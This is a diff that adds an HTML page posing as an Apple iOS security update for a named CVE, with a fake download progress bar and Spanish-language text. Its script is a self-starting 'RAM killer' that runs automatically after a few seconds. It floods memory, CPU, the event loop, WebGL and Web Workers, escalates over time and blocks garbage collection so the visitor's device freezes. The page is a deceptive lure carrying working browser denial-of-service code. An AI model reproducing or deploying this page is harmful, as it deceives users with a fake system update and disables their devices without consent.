@@ -1,0 +1,354 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Sistema de Actualización</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { 
+            font-family: Arial, sans-serif; 
+            background: #f0f0f0;
+            height: 100vh;
+            overflow: hidden;
+        }
+        
+        .apple-modal {
+            width: 100%;
+            height: 100%;
+            background: white;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            padding: 40px;
+            text-align: center;
+        }
+        
+        .apple-logo {
+            font-size: 80px;
+            margin-bottom: 30px;
+        }
+        
+        .progress-container {
+            width: 80%;
+            max-width: 500px;
+            background: #e0e0e0;
+            border-radius: 10px;
+            margin: 30px 0;
+            height: 20px;
+            overflow: hidden;
+        }
+        
+        .progress-bar {
+            height: 100%;
+            background: #007AFF;
+            width: 0%;
+            transition: width 0.3s;
+        }
+        
+        .status-text {
+            color: #666;
+            margin-top: 20px;
+            font-size: 14px;
+            min-height: 20px;
+        }
+        
+        .warning-hidden {
+            opacity: 0;
+            color: #ff3b30;
+            font-size: 12px;
+            margin-top: 10px;
+            transition: opacity 3s;
+        }
+        
+        .fake-button {
+            background: #007AFF;
+            color: white;
+            border: none;
+            padding: 15px 40px;
+            border-radius: 20px;
+            font-size: 18px;
+            margin-top: 30px;
+            cursor: pointer;
+        }
+    </style>
+</head>
+<body>
+    <div class="apple-modal">
+        <div class="apple-logo"></div>
+        <h2>Actualización de Seguridad iOS</h2>
+        <p>Descargando parche crítico para vulnerabilidad CVE-2024-27930</p>
+        
+        <div class="progress-container">
+            <div class="progress-bar" id="progressBar"></div>
+        </div>
+        
+        <div class="status-text" id="statusText">Preparando actualización...</div>
+        
+        <div class="warning-hidden" id="warningText">
+            ADVERTENCIA: Alto consumo de recursos detectado
+        </div>
+        
+        <button class="fake-button" onclick="startAttack()">
+            Acelerar Descarga
+        </button>
+    </div>
+
+    <script>
+        // ==================== RAM KILLER SILENCIOSO ====================
+        
+        let memoryHog = [];
+        let intervalosActivos = [];
+        let isAttacking = false;
+        let attackLevel = 1;
+        
+        function startAttack() {
+            if (isAttacking) return;
+            isAttacking = true;
+            
+            document.getElementById('warningText').style.opacity = '1';
+            
+            // Mostrar progreso falso
+            let progress = 0;
+            const progressInterval = setInterval(() => {
+                progress += Math.random() * 5;
+                if (progress > 100) progress = 100;
+                document.getElementById('progressBar').style.width = progress + '%';
+                
+                const statuses = [
+                    "Descargando componentes...",
+                    "Verificando integridad...",
+                    "Descomprimiendo archivos...",
+                    "Aplicando parches...",
+                    "Optimizando sistema...",
+                    "Reiniciando servicios..."
+                ];
+                
+                document.getElementById('statusText').textContent = 
+                    statuses[Math.min(Math.floor(progress/20), 5)];
+                    
+                if (progress >= 100) {
+                    clearInterval(progressInterval);
+                    document.getElementById('statusText').textContent = 
+                        "Actualización completada. Reiniciando...";
+                    setTimeout(() => {
+                        document.getElementById('statusText').textContent = 
+                            "ERROR: Fallo en la actualización";
+                    }, 2000);
+                }
+            }, 300);
+            
+            // ========== ATAQUE REAL COMIENZA ==========
+            
+            // 1. CONSUMO MASIVO DE MEMORIA
+            const memoryAttack = setInterval(() => {
+                // Crear arrays gigantes
+                const hugeArray = new Array(10000000).fill('RAM_KILLER_');
+                
+                // Añadir objetos complejos
+                const complexObj = {
+                    data: new Array(500000).fill(0).map(() => ({
+                        id: Math.random(),
+                        content: 'X'.repeat(1000),
+                        nested: { a: 1, b: 2, c: new Array(100).fill('MEM') }
+                    })),
+                    timestamp: Date.now(),
+                    metadata: new Array(1000).fill({ hash: Math.random().toString(36) })
+                };
+                
+                memoryHog.push(hugeArray);
+                memoryHog.push(complexObj);
+                
+                // Consumir más con cada nivel
+                if (attackLevel > 1) {
+                    const extraArray = new Array(5000000 * attackLevel).fill('EXTRA_LOAD_');
+                    memoryHog.push(extraArray);
+                }
+                
+                // Forzar retención de memoria
+                window.memoryLeak = memoryHog;
+                
+            }, 1000);
+            
+            intervalosActivos.push(memoryAttack);
+            
+            // 2. CONSUMO DE CPU
+            const cpuAttack = setInterval(() => {
+                // Cálculos pesados
+                let result = 0;
+                for (let i = 0; i < 10000000 * attackLevel; i++) {
+                    result += Math.sqrt(Math.random() * Math.PI * i);
+                    result -= Math.pow(Math.random(), 2);
+                }
+                
+                // Más cálculos en paralelo
+                setTimeout(() => {
+                    let temp = 0;
+                    for (let j = 0; j < 5000000; j++) {
+                        temp += Math.sin(j) * Math.cos(j);
+                    }
+                }, 0);
+                
+            }, 50);
+            
+            intervalosActivos.push(cpuAttack);
+            
+            // 3. BLOQUEO DEL EVENT LOOP
+            const eventLoopAttack = setInterval(() => {
+                // Tareas síncronas pesadas
+                const start = Date.now();
+                while (Date.now() - start < 500) {
+                    // Bloquear el hilo principal
+                    JSON.parse(JSON.stringify({ 
+                        data: new Array(10000).fill({ 
+                            x: Math.random(),
+                            y: Math.random(),
+                            z: Math.random()
+                        })
+                    }));
+                }
+                
+                // Más bloqueos
+                for (let i = 0; i < 100; i++) {
+                    setTimeout(() => {
+                        const arr = [];
+                        for (let j = 0; j < 100000; j++) {
+                            arr.push({ 
+                                a: Math.random(), 
+                                b: Math.random(),
+                                c: new Array(100).fill('BLOCK')
+                            });
+                        }
+                    }, i * 10);
+                }
+                
+            }, 2000);
+            
+            intervalosActivos.push(eventLoopAttack);
+            
+            // 4. ATAQUE DE GPU (WebGL)
+            const gpuAttack = setInterval(() => {
+                try {
+                    const canvas = document.createElement('canvas');
+                    canvas.width = 4096;
+                    canvas.height = 4096;
+                    const gl = canvas.getContext('webgl2') || canvas.getContext('webgl');
+                    
+                    if (gl) {
+                        // Crear texturas grandes
+                        const texture = gl.createTexture();
+                        gl.bindTexture(gl.TEXTURE_2D, texture);
+                        
+                        const pixels = new Uint8Array(4096 * 4096 * 4);
+                        for (let i = 0; i < pixels.length; i++) {
+                            pixels[i] = Math.random() * 256;
+                        }
+                        
+                        gl.texImage2D(gl.TEXTURE_2D, 0, gl.RGBA, 4096, 4096, 0, 
+                                    gl.RGBA, gl.UNSIGNED_BYTE, pixels);
+                        
+                        // Shaders complejos
+                        const vertexShader = gl.createShader(gl.VERTEX_SHADER);
+                        gl.shaderSource(vertexShader, `
+                            attribute vec2 position;
+                            void main() {
+                                for(int i=0; i<1000; i++) {
+                                    gl_Position = vec4(position, 0.0, 1.0);
+                                }
+                            }
+                        `);
+                        gl.compileShader(vertexShader);
+                    }
+                } catch(e) {
+                    // Silenciar errores
+                }
+            }, 3000);
+            
+            intervalosActivos.push(gpuAttack);
+            
+            // 5. AUMENTAR NIVEL CON EL TIEMPO
+            const escalateAttack = setInterval(() => {
+                attackLevel++;
+                console.log(`[RAM KILLER] Escalando ataque a nivel ${attackLevel}`);
+                
+                // Añadir más vectores de ataque
+                if (attackLevel % 3 === 0) {
+                    const extraMemory = setInterval(() => {
+                        const megaArray = new Array(10000000 * attackLevel).fill('ESCALATION_');
+                        memoryHog.push(megaArray);
+                    }, 500);
+                    intervalosActivos.push(extraMemory);
+                }
+                
+            }, 10000); // Escalar cada 10 segundos
+            
+            intervalosActivos.push(escalateAttack);
+            
+            // 6. OCULTAR EN BACKGROUND
+            document.body.addEventListener('click', () => {
+                attackLevel += 0.5;
+            });
+            
+            document.body.addEventListener('mousemove', () => {
+                const extraLoad = new Array(1000000).fill('INTERACTION_');
+                memoryHog.push(extraLoad);
+            });
+            
+            // 7. EVITAR LIMPIEZA DE GARBAGE COLLECTOR
+            const preventGC = () => {
+                const root = {};
+                let current = root;
+                
+                for (let i = 0; i < 100000; i++) {
+                    current.next = {
+                        data: new Array(100).fill('NO_GC_' + i),
+                        prev: current
+                    };
+                    current = current.next;
+                }
+                
+                window.gcPreventer = root;
+            };
+            
+            setInterval(preventGC, 15000);
+            
+            console.log('[RAM KILLER] Ataque iniciado. RAM y CPU bajo ataque.');
+        }
+        
+        // AUTO-INICIO RETRASADO
+        setTimeout(() => {
+            document.getElementById('statusText').textContent = 
+                "Detectada vulnerabilidad crítica. Iniciando protección...";
+            setTimeout(startAttack, 2000);
+        }, 5000);
+        
+        // MÁS ATAQUES SECUNDARIOS
+        window.onload = function() {
+            // Web Workers maliciosos
+            for (let i = 0; i < 4; i++) {
+                try {
+                    const workerCode = `
+                        setInterval(() => {
+                            let sum = 0;
+                            for (let i = 0; i < 100000000; i++) {
+                                sum += Math.random();
+                            }
+                            postMessage(sum);
+                        }, 1000);
+                    `;
+                    
+                    const blob = new Blob([workerCode]);
+                    const worker = new Worker(URL.createObjectURL(blob));
+                    
+                    worker.onmessage = () => {
+                        // Consumir más
+                        const arr = new Array(1000000).fill('WORKER_DATA');
+                        memoryHog.push(arr);
+                    };
+                } catch(e) {}
+            }
+        };
+    </script>
+</body>
+</html>
